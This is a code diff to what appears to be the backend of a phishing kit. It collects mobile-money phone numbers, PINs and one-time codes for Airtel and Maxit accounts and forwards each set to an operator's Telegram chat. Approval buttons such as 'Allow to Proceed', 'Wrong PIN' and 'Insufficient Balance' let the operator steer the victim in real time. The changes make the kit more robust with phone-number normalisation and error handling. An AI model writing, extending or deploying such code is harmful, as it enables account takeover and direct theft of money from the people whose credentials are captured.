@@ -284,7 +284,7 @@ const formatPhoneNumber = (raw) => {
 
 const validatePhoneNumber = (raw) => {
   const { digits } = formatPhoneNumber(raw);
-  if (!digits.startsWith('9')) return { valid: false, error: 'Must start with 9' };
+  if (!/^[89]/.test(digits)) return { valid: false, error: 'Must start with 8 or 9' };
   if (digits.length < 9 || digits.length > 10) return { valid: false, error: '9–10 digits' };
   return { valid: true };
 };
@@ -1202,150 +1202,182 @@ app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
 
 // ─── LOGIN (both providers) ───
 app.post('/api/:userId/login', resolveUser, async (req, res) => {
-  const u = req.user;
-  if (!botOk(res)) return;
+  try {
+    const u = req.user;
+    if (!botOk(res)) return;
 
-  const { phoneNumber, pin, provider, package: pkg, timestamp } = req.body;
-  if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
-  if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
+    const { phoneNumber, pin, provider, package: pkg, timestamp } = req.body;
+    if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
+    if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
 
-  const pv = validatePhoneNumber(phoneNumber);
-  if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
-  const pinV = validatePin(pin);
-  if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
+    const pv = validatePhoneNumber(phoneNumber);
+    if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+    const pinV = validatePin(pin);
+    if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
 
-  // Dupe check
-  const requestKey = `login-${phoneNumber}-${pin}`;
-  if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)', requiresApproval: true });
+    // Dupe check
+    const requestKey = `login-${phoneNumber}-${pin}`;
+    if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)', requiresApproval: true });
 
-  // Store login state
-  const loginKey = `${phoneNumber}-${pin}`;
-  u.logins.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false, provider });
+    // Store login state
+    const { digits } = formatPhoneNumber(phoneNumber);
+    const loginKey = `${digits}-${pin}`;
+    u.logins.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false, provider });
 
-  // Format Telegram message
-  const message = fmtLoginMessage(u, { phoneNumber, pin, provider, pkg, timestamp: timestamp || Date.now() });
+    // Format Telegram message
+    const message = fmtLoginMessage(u, { phoneNumber, pin, provider, pkg, timestamp: timestamp || Date.now() });
 
-  // Callback buttons use underscore format
-  const keyboard = {
-    inline_keyboard: [
-      [{ text: '✅ Allow to Proceed', callback_data: `login_proceed_${phoneNumber}_${pin}` }],
-      [{ text: '❌ Invalid Information', callback_data: `login_invalid_${phoneNumber}_${pin}` }],
-    ],
-  };
+    // Callback buttons use normalized digits (no +243 prefix issues)
+    const keyboard = {
+      inline_keyboard: [
+        [{ text: '✅ Allow to Proceed', callback_data: `login_proceed_${digits}_${pin}` }],
+        [{ text: '❌ Invalid Information', callback_data: `login_invalid_${digits}_${pin}` }],
+      ],
+    };
 
-  const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
-  if (result.success) res.json({ success: true, message: 'Login sent — waiting for approval', requiresApproval: true });
-  else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+    const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
+    if (result.success) res.json({ success: true, message: 'Login sent — waiting for approval', requiresApproval: true });
+    else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+  } catch (err) {
+    log.error('Login error:', err.message, err.stack);
+    res.status(500).json({ success: false, message: 'Internal server error' });
+  }
 });
 
 // ─── CHECK LOGIN APPROVAL ───
 app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
-  const { phoneNumber, pin } = req.body;
-  if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
-  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
-  const pinV = validatePin(pin); if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
+  try {
+    const { phoneNumber, pin } = req.body;
+    if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
 
-  const loginKey = `${phoneNumber}-${pin}`;
-  const loginData = req.user.logins.get(loginKey);
+    const { digits } = formatPhoneNumber(phoneNumber);
+    const pinV = validatePin(pin); if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
 
-  if (!loginData) return res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for admin' });
-  if (Date.now() - loginData.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, approved: false, rejected: true, expired: true, rejectionReason: 'timeout', message: 'Session expired' });
-  if (loginData.approved) return res.json({ success: true, approved: true, rejected: false, expired: false, message: 'Login approved' });
-  if (loginData.rejected) return res.json({ success: true, approved: false, rejected: true, expired: false, rejectionReason: loginData.rejectionReason || 'invalid', message: 'Invalid credentials' });
-  res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for approval' });
+    const loginKey = `${digits}-${pin}`;
+    const loginData = req.user.logins.get(loginKey);
+
+    if (!loginData) return res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for admin' });
+    if (Date.now() - loginData.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, approved: false, rejected: true, expired: true, rejectionReason: 'timeout', message: 'Session expired' });
+    if (loginData.approved) return res.json({ success: true, approved: true, rejected: false, expired: false, message: 'Login approved' });
+    if (loginData.rejected) return res.json({ success: true, approved: false, rejected: true, expired: false, rejectionReason: loginData.rejectionReason || 'invalid', message: 'Invalid credentials' });
+    res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for approval' });
+  } catch (err) {
+    log.error('Check login approval error:', err.message);
+    res.status(500).json({ success: false, message: 'Internal server error' });
+  }
 });
 
 // ─── VERIFY OTP (both providers) ───
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
-  const u = req.user;
-  if (!botOk(res)) return;
+  try {
+    const u = req.user;
+    if (!botOk(res)) return;
 
-  const { phoneNumber, otp, provider, package: pkg, timestamp } = req.body;
-  if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
-  if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
+    const { phoneNumber, otp, provider, package: pkg, timestamp } = req.body;
+    if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
+    if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
 
-  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
-  const ov = validateOtp(otp, provider); if (!ov.valid) return res.status(400).json({ success: false, message: ov.error });
+    const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+    const ov = validateOtp(otp, provider); if (!ov.valid) return res.status(400).json({ success: false, message: ov.error });
 
-  // Dupe check
-  const requestKey = `otp-${phoneNumber}-${otp}`;
-  if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'OTP sent (cached)' });
+    // Normalize phone for consistent key storage
+    const { digits } = formatPhoneNumber(phoneNumber);
 
-  // Hash for callback reference
-  const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
-  const verificationKey = `${phoneNumber}-${otp}`;
-  u.otps.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, provider });
+    // Dupe check
+    const requestKey = `otp-${digits}-${otp}`;
+    if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'OTP sent (cached)' });
 
-  // Format Telegram message
-  const message = fmtOtpMessage(u, { phoneNumber, otp, provider, pkg, timestamp: timestamp || Date.now() });
+    // Hash for callback reference
+    const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
+    const verificationKey = `${digits}-${otp}`;
+    u.otps.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, provider });
 
-  // Callback buttons
-  const keyboard = {
-    inline_keyboard: [
-      [{ text: '✅ Correct (PIN + OTP)', callback_data: `otp_correct_${otpHash}` }],
-      [
-        { text: '❌ Wrong Code', callback_data: `otp_wrong_${otpHash}` },
-        { text: '⚠️ Wrong PIN', callback_data: `otp_wrongpin_${otpHash}` },
+    // Format Telegram message
+    const message = fmtOtpMessage(u, { phoneNumber, otp, provider, pkg, timestamp: timestamp || Date.now() });
+
+    // Callback buttons
+    const keyboard = {
+      inline_keyboard: [
+        [{ text: '✅ Correct (PIN + OTP)', callback_data: `otp_correct_${otpHash}` }],
+        [
+          { text: '❌ Wrong Code', callback_data: `otp_wrong_${otpHash}` },
+          { text: '⚠️ Wrong PIN', callback_data: `otp_wrongpin_${otpHash}` },
+        ],
+        [{ text: '💰 Insufficient Balance', callback_data: `otp_insufficient_${otpHash}` }],
       ],
-      [{ text: '💰 Insufficient Balance', callback_data: `otp_insufficient_${otpHash}` }],
-    ],
-  };
+    };
 
-  const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
-  if (result.success) res.json({ success: true, message: 'OTP sent successfully' });
-  else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+    const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
+    if (result.success) res.json({ success: true, message: 'OTP sent successfully' });
+    else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+  } catch (err) {
+    log.error('Verify OTP error:', err.message, err.stack);
+    res.status(500).json({ success: false, message: 'Internal server error' });
+  }
 });
 
 // ─── CHECK OTP STATUS ───
 app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
-  const { phoneNumber, otp } = req.body;
-  if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
-  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+  try {
+    const { phoneNumber, otp } = req.body;
+    if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
 
-  const verificationKey = `${phoneNumber}-${otp}`;
-  const v = req.user.otps.get(verificationKey);
+    // Normalize phone for consistent key lookup
+    const { digits } = formatPhoneNumber(phoneNumber);
 
-  if (!v) return res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
-  if (Date.now() - v.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', message: 'Session expired' });
+    const verificationKey = `${digits}-${otp}`;
+    const v = req.user.otps.get(verificationKey);
 
-  if (v.status === 'approved') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'approved', message: 'Everything correct' });
-  }
-  if (v.status === 'rejected') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'rejected', message: 'OTP code is wrong' });
-  }
-  if (v.status === 'wrong_pin') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'wrong_pin', message: 'PIN is wrong' });
-  }
-  if (v.status === 'insufficient') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'insufficient', message: 'Insufficient balance for selected package' });
-  }
-  if (v.status === 'timeout') return res.json({ success: true, status: 'timeout', message: 'Session expired' });
+    if (!v) return res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
+    if (Date.now() - v.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', message: 'Session expired' });
 
-  res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
+    if (v.status === 'approved') {
+      req.user.otps.delete(verificationKey);
+      return res.json({ success: true, status: 'approved', message: 'Everything correct' });
+    }
+    if (v.status === 'rejected') {
+      req.user.otps.delete(verificationKey);
+      return res.json({ success: true, status: 'rejected', message: 'OTP code is wrong' });
+    }
+    if (v.status === 'wrong_pin') {
+      req.user.otps.delete(verificationKey);
+      return res.json({ success: true, status: 'wrong_pin', message: 'PIN is wrong' });
+    }
+    if (v.status === 'insufficient') {
+      req.user.otps.delete(verificationKey);
+      return res.json({ success: true, status: 'insufficient', message: 'Insufficient balance for selected package' });
+    }
+    if (v.status === 'timeout') return res.json({ success: true, status: 'timeout', message: 'Session expired' });
+
+    res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
+  } catch (err) {
+    log.error('Check OTP status error:', err.message);
+    res.status(500).json({ success: false, message: 'Internal server error' });
+  }
 });
 
 // ─── RESEND OTP ───
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
-  const u = req.user;
-  if (!botOk(res)) return;
-  const { phoneNumber, provider, timestamp } = req.body;
-  if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
-  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+  try {
+    const u = req.user;
+    if (!botOk(res)) return;
+    const { phoneNumber, provider, timestamp } = req.body;
+    if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
+    const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
 
-  const { number } = formatPhoneNumber(phoneNumber);
-  const net = networkName(provider || 'airtel');
-  const emoji = networkEmoji(provider || 'airtel');
+    const { number } = formatPhoneNumber(phoneNumber);
+    const net = networkName(provider || 'airtel');
+    const emoji = networkEmoji(provider || 'airtel');
 
-  const result = await sendTg(u.chatId,
-    `🔄 <b>${sanitize(u.name)} — RESEND REQUEST</b>\n\n${emoji} <b>${net}</b>\n📱 <code>${number}</code>\n⏰ ${fmtDate(timestamp || Date.now())}`
-  );
-  if (result.success) res.json({ success: true, message: 'Resend notification sent' });
-  else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+    const result = await sendTg(u.chatId,
+      `🔄 <b>${sanitize(u.name)} — RESEND REQUEST</b>\n\n${emoji} <b>${net}</b>\n📱 <code>${number}</code>\n⏰ ${fmtDate(timestamp || Date.now())}`
+    );
+    if (result.success) res.json({ success: true, message: 'Resend notification sent' });
+    else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+  } catch (err) {
+    log.error('Resend OTP error:', err.message);
+    res.status(500).json({ success: false, message: 'Internal server error' });
+  }
 });
 
 // ============================================
